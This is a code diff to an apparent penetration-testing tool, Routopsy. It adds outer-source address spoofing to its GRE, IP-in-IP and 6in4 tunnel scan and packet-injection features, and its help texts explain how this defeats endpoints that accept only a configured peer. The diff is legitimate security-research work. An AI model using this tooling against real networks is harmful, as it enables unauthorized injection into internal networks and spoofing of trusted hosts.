@@ -150,7 +150,8 @@ def run_vxlan_scan(interface, target, overlay, vni_spec, ports, timeout):
             print('        (confirmed live; no overlay host IP/MAC leaked in the reply)')
 
 
-def run_gre_scan(interface, target, overlay, inner_target, inner_src, keys, timeout):
+def run_gre_scan(interface, target, overlay, inner_target, inner_src, keys, timeout,
+                 outer_src=None):
     """Self-contained GRE recon: prove a tunnel endpoint decapsulates unvalidated GRE.
 
     Per CVE-2024-7595, many GRE endpoints decapsulate any GRE packet addressed to
@@ -192,7 +193,8 @@ def run_gre_scan(interface, target, overlay, inner_target, inner_src, keys, time
                       target, keytxt, hit['responder']))
 
     hits = gre.scan(target, inner_targets, interface, inner_src=src,
-                    keys=key_list, timeout=timeout, progress=_progress)
+                    keys=key_list, timeout=timeout, progress=_progress,
+                    outer_src=outer_src)
 
     if not hits:
         print(Fore.YELLOW + Style.BRIGHT +
@@ -211,7 +213,8 @@ def run_gre_scan(interface, target, overlay, inner_target, inner_src, keys, time
           '    => you can inject inner packets into the network behind {}.'.format(target))
 
 
-def run_ipip_scan(interface, target, overlay, inner_target, inner_src, timeout):
+def run_ipip_scan(interface, target, overlay, inner_target, inner_src, timeout,
+                  outer_src=None):
     """Self-contained IP-in-IP recon: prove an endpoint decapsulates unvalidated IP-in-IP.
 
     Per CVE-2020-10136 (the IP-in-IP member of CERT/CC VU#199397), many endpoints
@@ -247,7 +250,7 @@ def run_ipip_scan(interface, target, overlay, inner_target, inner_src, timeout):
                       target, hit['responder']))
 
     hits = ipip.scan(target, inner_targets, interface, inner_src=src,
-                     timeout=timeout, progress=_progress)
+                     timeout=timeout, progress=_progress, outer_src=outer_src)
 
     if not hits:
         print(Fore.YELLOW + Style.BRIGHT +
@@ -265,7 +268,8 @@ def run_ipip_scan(interface, target, overlay, inner_target, inner_src, timeout):
           '    => you can inject inner packets into the network behind {}.'.format(target))
 
 
-def run_ipip_inject(interface, target, inner_target, inner_src, spoof_src, count, listen):
+def run_ipip_inject(interface, target, inner_target, inner_src, spoof_src, count, listen,
+                    outer_src=None):
     """Self-contained IP-in-IP injection: push an inner packet into the far network.
 
     Once --ipip-scan confirms an endpoint decapsulates unvalidated IP-in-IP, this
@@ -296,7 +300,8 @@ def run_ipip_inject(interface, target, inner_target, inner_src, spoof_src, count
         print(Fore.YELLOW + Style.BRIGHT + '[-]  sent {}/{}'.format(i, total))
 
     result = ipip.inject(target, src, inner_target, interface,
-                         count=count, listen=listen, progress=_progress)
+                         count=count, listen=listen, progress=_progress,
+                         outer_src=outer_src)
 
     print(Fore.GREEN + Style.BRIGHT +
           '[+]Injected {} IP-in-IP-encapsulated packet(s) toward {}.'.format(
@@ -318,7 +323,8 @@ def run_ipip_inject(interface, target, inner_target, inner_src, spoof_src, count
               'target network to confirm delivery.')
 
 
-def run_sit_scan(interface, target, overlay, inner_target, inner_src, timeout):
+def run_sit_scan(interface, target, overlay, inner_target, inner_src, timeout,
+                 outer_src=None):
     """Self-contained 6in4/SIT recon: prove an endpoint decapsulates unvalidated 6in4.
 
     Per CVE-2025-23018 (the IPv6-inner member of CERT/CC VU#199397), many endpoints
@@ -359,7 +365,7 @@ def run_sit_scan(interface, target, overlay, inner_target, inner_src, timeout):
                       target, hit['responder']))
 
     hits = sit.scan(target, inner_targets, interface, inner_src=src,
-                    timeout=timeout, progress=_progress)
+                    timeout=timeout, progress=_progress, outer_src=outer_src)
 
     if not hits:
         print(Fore.YELLOW + Style.BRIGHT +
@@ -378,7 +384,8 @@ def run_sit_scan(interface, target, overlay, inner_target, inner_src, timeout):
           '    => you can inject inner IPv6 packets into the network behind {}.'.format(target))
 
 
-def run_sit_inject(interface, target, inner_target, inner_src, spoof_src, count, listen):
+def run_sit_inject(interface, target, inner_target, inner_src, spoof_src, count, listen,
+                   outer_src=None):
     """Self-contained 6in4/SIT injection: push an inner IPv6 packet into the far network.
 
     Once --sit-scan confirms an endpoint decapsulates unvalidated 6in4, this wraps
@@ -414,7 +421,8 @@ def run_sit_inject(interface, target, inner_target, inner_src, spoof_src, count,
         print(Fore.YELLOW + Style.BRIGHT + '[-]  sent {}/{}'.format(i, total))
 
     result = sit.inject(target, src, inner_target, interface,
-                        count=count, listen=listen, progress=_progress)
+                        count=count, listen=listen, progress=_progress,
+                        outer_src=outer_src)
 
     print(Fore.GREEN + Style.BRIGHT +
           '[+]Injected {} 6in4-encapsulated packet(s) toward {}.'.format(
@@ -437,7 +445,7 @@ def run_sit_inject(interface, target, inner_target, inner_src, spoof_src, count,
 
 
 def run_gre_inject(interface, target, inner_target, inner_src, spoof_src, key,
-                   count, listen):
+                   count, listen, outer_src=None):
     """Self-contained GRE injection: push an inner packet into the far network.
 
     Once --gre-scan confirms an endpoint decapsulates unvalidated GRE, this wraps
@@ -468,7 +476,8 @@ def run_gre_inject(interface, target, inner_target, inner_src, spoof_src, key,
         print(Fore.YELLOW + Style.BRIGHT + '[-]  sent {}/{}'.format(i, total))
 
     result = gre.inject(target, src, inner_target, interface, key=key,
-                        count=count, listen=listen, progress=_progress)
+                        count=count, listen=listen, progress=_progress,
+                        outer_src=outer_src)
 
     print(Fore.GREEN + Style.BRIGHT +
           '[+]Injected {} GRE-encapsulated packet(s) toward {}.'.format(
@@ -1445,6 +1454,7 @@ def cli():
     parser.add_argument('--gre-overlay', required=False, metavar='CIDR', help='Network expected behind the GRE endpoint (e.g. 10.20.20.0/24); Routopsy probes the likely hosts in it (.1/.254) as inner targets for --gre-scan.')
     parser.add_argument('--gre-inner-target', required=False, metavar='IP', help='A single internal IP to probe as the inner destination for --gre-scan (e.g. the endpoint\'s inside interface or a host behind it). Overrides --gre-overlay.')
     parser.add_argument('--gre-inner-src', required=False, metavar='IP', help='Source address for the inner probe (must route back to you); defaults to the --interface IP. The decapsulated reply returns here.')
+    parser.add_argument('--gre-outer-src', required=False, metavar='IP', help='Spoof the OUTER tunnel source for --gre-scan/--gre-inject. Endpoints that validate the tunnel source (e.g. RouterOS, which decapsulates only from the configured peer) ignore GRE from anyone else; set this to the configured peer\'s address to defeat that. The inner source still routes the reply back to you, so keep --gre-inner-src reachable. Needs an on-path/same-segment position (or no egress BCP38) for the spoofed source to reach the endpoint.')
     parser.add_argument('--gre-key', required=False, metavar='KEY', help='GRE key(s) to try for --gre-scan (RFC 2890; comma-separated 32-bit ints). Routopsy always tries no-key first, then each key. Not a brute-forcer. For --gre-inject a single key is used.')
     parser.add_argument('--gre-inject', required=False, metavar='ENDPOINT_IP', help='GRE injection (self-contained): once --gre-scan confirms the endpoint decapsulates unvalidated GRE, wrap an ICMP echo in GRE and inject it into the network behind it. Needs --interface and --gre-inner-target. Set --gre-spoof-src to forge a trusted internal source (one-way); pair with --gre-listen to confirm a round-trip foothold.')
     parser.add_argument('--gre-spoof-src', required=False, metavar='IP', help='Forge this inner source address for --gre-inject (spoof a trusted internal host onto the far segment). One-way: replies route to the forged address, not to you. Without it, the inner source defaults to the --interface IP (round-trips).')
@@ -1458,6 +1468,7 @@ def cli():
     parser.add_argument('--ipip-overlay', required=False, metavar='CIDR', help='Network expected behind the IP-in-IP endpoint (e.g. 10.20.20.0/24); Routopsy probes the likely hosts in it (.1/.254) as inner targets for --ipip-scan.')
     parser.add_argument('--ipip-inner-target', required=False, metavar='IP', help='A single internal IP to probe as the inner destination for --ipip-scan (e.g. the endpoint\'s inside interface or a host behind it). Overrides --ipip-overlay.')
     parser.add_argument('--ipip-inner-src', required=False, metavar='IP', help='Source address for the inner probe (must route back to you); defaults to the --interface IP. The decapsulated reply returns here.')
+    parser.add_argument('--ipip-outer-src', required=False, metavar='IP', help='Spoof the OUTER tunnel source for --ipip-scan/--ipip-inject. Endpoints that validate the tunnel source (e.g. RouterOS, which decapsulates only from the configured peer) ignore IP-in-IP from anyone else; set this to the configured peer\'s address to defeat that. The inner source still routes the reply back to you, so keep --ipip-inner-src reachable. Needs an on-path/same-segment position (or no egress BCP38) for the spoofed source to reach the endpoint.')
     parser.add_argument('--ipip-inject', required=False, metavar='ENDPOINT_IP', help='IP-in-IP injection (self-contained): once --ipip-scan confirms the endpoint decapsulates unvalidated IP-in-IP, wrap an ICMP echo in an outer IPv4 header and inject it into the network behind it. Needs --interface and --ipip-inner-target. Set --ipip-spoof-src to forge a trusted internal source (one-way); pair with --ipip-listen to confirm a round-trip foothold.')
     parser.add_argument('--ipip-spoof-src', required=False, metavar='IP', help='Forge this inner source address for --ipip-inject (spoof a trusted internal host onto the far segment). One-way: replies route to the forged address, not to you. Without it, the inner source defaults to the --interface IP (round-trips).')
     parser.add_argument('--ipip-count', required=False, type=int, default=3, metavar='N', help='Number of inner packets to inject for --ipip-inject (default 3).')
@@ -1470,6 +1481,7 @@ def cli():
     parser.add_argument('--sit-overlay', required=False, metavar='CIDR', help='IPv6 network expected behind the 6in4 endpoint (e.g. 2001:db8:20::/64); Routopsy probes its first host (::1) as the inner target for --sit-scan.')
     parser.add_argument('--sit-inner-target', required=False, metavar='IP6', help='A single internal IPv6 to probe as the inner destination for --sit-scan (e.g. the endpoint\'s inside interface or a host behind it). Overrides --sit-overlay.')
     parser.add_argument('--sit-inner-src', required=False, metavar='IP6', help='IPv6 source for the inner probe (must route back to you); defaults to a global IPv6 on --interface. The decapsulated reply returns here.')
+    parser.add_argument('--sit-outer-src', required=False, metavar='IP', help='Spoof the OUTER (IPv4) tunnel source for --sit-scan/--sit-inject. Endpoints that validate the tunnel source (e.g. RouterOS, which decapsulates only from the configured peer) ignore 6in4 from anyone else; set this to the configured peer\'s IPv4 address to defeat that. The inner IPv6 source still routes the reply back to you, so keep --sit-inner-src reachable. Needs an on-path/same-segment position (or no egress BCP38) for the spoofed source to reach the endpoint.')
     parser.add_argument('--sit-inject', required=False, metavar='ENDPOINT_IP', help='6in4/SIT injection (self-contained): once --sit-scan confirms the endpoint decapsulates unvalidated 6in4, wrap an ICMPv6 echo in an outer IPv4 header (proto 41) and inject it into the IPv6 network behind it. Needs --interface and --sit-inner-target. Set --sit-spoof-src to forge a trusted internal IPv6 source (one-way); pair with --sit-listen to confirm a round-trip foothold.')
     parser.add_argument('--sit-spoof-src', required=False, metavar='IP6', help='Forge this inner IPv6 source for --sit-inject (spoof a trusted internal host onto the far segment). One-way: replies route to the forged address, not to you. Without it, the inner source defaults to a global IPv6 on --interface (round-trips).')
     parser.add_argument('--sit-count', required=False, type=int, default=3, metavar='N', help='Number of inner packets to inject for --sit-inject (default 3).')
@@ -1531,7 +1543,8 @@ def cli():
                 sys.exit(1)
         run_gre_scan(args.interface, args.gre_scan, args.gre_overlay,
                      args.gre_inner_target, args.gre_inner_src, gre_keys,
-                     float(args.scan_timeout) if args.scan_timeout else 2.0)
+                     float(args.scan_timeout) if args.scan_timeout else 2.0,
+                     outer_src=args.gre_outer_src)
         sys.exit(0)
 
     # --gre-inject is the Phase 2 companion: inject an inner packet into the
@@ -1549,7 +1562,8 @@ def cli():
                 sys.exit(1)
         run_gre_inject(args.interface, args.gre_inject, args.gre_inner_target,
                        args.gre_inner_src, args.gre_spoof_src, gre_key,
-                       args.gre_count, args.gre_listen)
+                       args.gre_count, args.gre_listen,
+                       outer_src=args.gre_outer_src)
         sys.exit(0)
 
     # --gre-connect is the Phase 3 kernel-GRE plumbing: create/remove a kernel
@@ -1578,7 +1592,8 @@ def cli():
             sys.exit(1)
         run_ipip_scan(args.interface, args.ipip_scan, args.ipip_overlay,
                       args.ipip_inner_target, args.ipip_inner_src,
-                      float(args.scan_timeout) if args.scan_timeout else 2.0)
+                      float(args.scan_timeout) if args.scan_timeout else 2.0,
+                      outer_src=args.ipip_outer_src)
         sys.exit(0)
 
     # --ipip-inject is the Phase 2 companion: inject an inner packet into the
@@ -1589,7 +1604,8 @@ def cli():
             sys.exit(1)
         run_ipip_inject(args.interface, args.ipip_inject, args.ipip_inner_target,
                         args.ipip_inner_src, args.ipip_spoof_src,
-                        args.ipip_count, args.ipip_listen)
+                        args.ipip_count, args.ipip_listen,
+                        outer_src=args.ipip_outer_src)
         sys.exit(0)
 
     # --ipip-connect is the Phase 3 kernel-IP-in-IP plumbing: create/remove a
@@ -1611,7 +1627,8 @@ def cli():
             sys.exit(1)
         run_sit_scan(args.interface, args.sit_scan, args.sit_overlay,
                      args.sit_inner_target, args.sit_inner_src,
-                     float(args.scan_timeout) if args.scan_timeout else 2.0)
+                     float(args.scan_timeout) if args.scan_timeout else 2.0,
+                     outer_src=args.sit_outer_src)
         sys.exit(0)
 
     # --sit-inject is the 6in4 companion: inject an inner IPv6 packet into the
@@ -1622,7 +1639,8 @@ def cli():
             sys.exit(1)
         run_sit_inject(args.interface, args.sit_inject, args.sit_inner_target,
                        args.sit_inner_src, args.sit_spoof_src,
-                       args.sit_count, args.sit_listen)
+                       args.sit_count, args.sit_listen,
+                       outer_src=args.sit_outer_src)
         sys.exit(0)
 
     # --sit-connect is the 6in4 kernel-tunnel plumbing: create/remove a kernel
